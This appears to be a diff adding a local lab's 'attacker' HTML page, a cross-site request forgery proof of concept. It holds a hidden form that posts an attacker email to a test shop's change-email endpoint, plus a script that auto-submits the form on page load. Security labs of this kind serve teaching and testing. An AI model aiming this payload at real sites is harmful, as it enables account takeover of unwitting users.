@@ -1,0 +1,27 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>Attacker Lab Site (Local CSRF PoC)</title>
+  <style>
+    body { font-family: system-ui, sans-serif; max-width: 640px; margin: 3rem auto; padding: 1rem; }
+    .box { border: 2px solid #dc2626; border-radius: 8px; padding: 1.25rem; background: #fef2f2; }
+  </style>
+</head>
+<body>
+  <div class="box">
+    <h1>Local Attacker Test Site (<code>attacker.test</code>)</h1>
+    <p>Controlled lab CSRF PoC targeting <code>http://shop.test:3000/change-email</code> (or <code>http://127.0.0.1:3000/change-email</code>).</p>
+    <form id="csrf-form" action="http://shop.test:3000/change-email" method="POST">
+      <input type="hidden" name="email" value="pwned-by-csrf@attacker.test" />
+      <button type="submit">Trigger CSRF Email Change</button>
+    </form>
+  </div>
+  <script>
+    // Auto-submit when ?auto=1 is passed in the local lab
+    if (new URLSearchParams(window.location.search).get('auto') === '1') {
+      document.getElementById('csrf-form').submit();
+    }
+  </script>
+</body>
+</html>
